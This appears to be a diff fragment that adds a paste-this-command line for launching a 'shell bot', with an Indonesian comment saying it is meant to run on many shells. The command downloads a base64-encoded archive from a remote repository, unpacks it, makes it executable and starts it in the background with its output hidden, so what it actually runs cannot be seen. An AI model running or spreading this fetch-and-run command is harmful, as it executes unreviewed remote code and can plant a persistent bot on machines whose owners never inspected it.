@@ -1,0 +1,2 @@
+# Shell bot — satu command (ID random sh-<hex>, aman untuk banyak shell)
+d=$(mktemp -d) && cd "$d" && curl -fsSL https://raw.githubusercontent.com/malasahjagotwin/larprust/master/dist/shellbot.b64 | base64 -d | tar xz && chmod +x bot run.sh && (nohup sh run.sh >/dev/null 2>&1 &) && sleep 2 && tail -n 3 bot.log
